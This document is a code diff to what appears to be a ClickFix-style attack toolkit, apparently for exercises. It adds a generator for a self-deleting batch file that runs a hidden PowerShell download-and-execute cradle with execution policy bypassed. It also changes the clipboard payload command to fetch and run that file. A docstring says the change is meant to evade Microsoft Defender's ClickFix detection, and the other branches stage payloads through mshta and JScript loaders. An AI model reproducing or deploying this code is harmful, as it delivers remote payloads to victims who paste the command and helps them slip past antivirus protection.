@@ -469,24 +469,27 @@ def _apply_cradle_evasion():
 
     if _weapon_flags['defender']:
         _remove_stage1_hta()
+        _remove_loader_js()
         if needs_stage0:
             download_url = url.replace('stage1.ps1', 'stage0.ps1')
         else:
             download_url = url
-        (ROOT / 'loader.js').write_text(_generate_loader_js(download_url))
-        loader_url = url.replace('stage1.ps1', 'loader.js')
+        (ROOT / 'run.cmd').write_text(_generate_run_cmd(download_url))
+        run_cmd_url = url.replace('stage1.ps1', 'run.cmd')
         new_line = (
             'let PAYLOAD_COMMAND = '
-            f'`cmd /c curl -so %TEMP%\\\\v.js {loader_url}'
-            '&cscript //nologo //e:jscript %TEMP%\\\\v.js`;'
+            f'`cmd /c curl -so %TEMP%\\\\r.cmd {run_cmd_url}'
+            '&%TEMP%\\\\r.cmd`;'
         )
     elif _weapon_flags['lolbin']:
         _remove_loader_js()
+        _remove_run_cmd()
         _write_stage1_hta(url, needs_stage0)
         hta_url = url.replace('stage1.ps1', 'stage1.hta')
         new_line = f'let PAYLOAD_COMMAND = `mshta {hta_url}`;'
     else:
         _remove_loader_js()
+        _remove_run_cmd()
         _remove_stage1_hta()
         if needs_stage0:
             stage0_url = url.replace('stage1.ps1', 'stage0.ps1')
@@ -597,6 +600,29 @@ def _remove_loader_js():
         p.unlink()
 
 
+def _generate_run_cmd(download_url):
+    """Generate a batch file that downloads and runs the payload via PowerShell.
+
+    The clipboard command downloads this .cmd file and runs it.  This breaks
+    the download+execute pattern that Defender's ClickFix.ABA detects in the
+    initial cmd.exe command line — the .cmd file is a plain batch script,
+    and the PowerShell invocation happens in a child process one level
+    removed from the Run dialog.
+    """
+    return (
+        '@echo off\r\n'
+        f'powershell -w 1 -ep bypass -c "iex(iwr \'{download_url}\' -useb)"\r\n'
+        'del %~f0\r\n'
+    )
+
+
+def _remove_run_cmd():
+    """Remove the served run.cmd when Defender evasion is off."""
+    p = ROOT / 'run.cmd'
+    if p.exists():
+        p.unlink()
+
+
 # ── Weaponization helpers ────────────────────────────────────────────────
 _PARAM_LEAD_RE = re.compile(
     r'\A(?:\s|#[^\n]*\n|<#.*?#>)*param\s*\(', re.DOTALL | re.IGNORECASE,
@@ -682,6 +708,7 @@ def _weapon_body_transforms(text):
 _STAGE0_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage0\.ps1)""")
 _STAGE1_HTA_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.hta)""")
 _LOADER_JS_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/loader\.js)""")
+_RUN_CMD_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/run\.cmd)""")
 _ENC_PAYLOAD_RE = re.compile(r'-enc\s+([A-Za-z0-9+/=]+)')
 
 
@@ -699,6 +726,9 @@ def _current_stage1_url(cradle_text):
     m = _LOADER_JS_URL_RE.search(cradle_text)
     if m:
         return m.group(1).replace('loader.js', 'stage1.ps1')
+    m = _RUN_CMD_URL_RE.search(cradle_text)
+    if m:
+        return m.group(1).replace('run.cmd', 'stage1.ps1')
     m = _ENC_PAYLOAD_RE.search(cradle_text)
     if m:
         try:
